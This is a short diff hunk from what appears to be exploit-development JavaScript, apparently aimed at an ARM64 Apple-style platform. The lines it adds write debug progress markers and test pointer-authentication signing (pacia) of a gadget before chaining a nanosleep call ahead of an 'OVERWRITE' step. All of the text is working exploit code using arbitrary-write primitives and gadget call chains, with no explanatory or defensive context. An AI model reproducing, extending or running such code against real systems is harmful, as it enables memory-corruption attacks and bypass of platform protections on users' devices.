@@ -929,6 +929,11 @@
     uwrite64(_marker_surface + 0x3F58n, tcall_DSSG);
     uwrite64(_marker_surface + 0x3F60n, tcall_X0LG);
     uwrite64(_marker_surface + 0x3F30n, tcall_DG);
+    uwrite64(_marker_surface + 0x3F28n, 0x5350333000000000n); // "SP33" — gadget dump done
+    // Test pacia with one gadget to verify signing works before tcall_insert_call
+    let _test_signed = pacia(tcall_DSSG, 0n);
+    uwrite64(_marker_surface + 0x3F28n, 0x5350333400000000n); // "SP34" — pacia test done
+    uwrite64(_marker_surface + 0x3F68n, _test_signed);
     // Call 1: nanosleep(500us) — brief delay before OVERWRITE
     tcall_insert_call(control_stack, data_stack, false, NANOSLEEP,
       rqtp, 0n, 0n, 0n, 0n, 0n, 0n, 0n
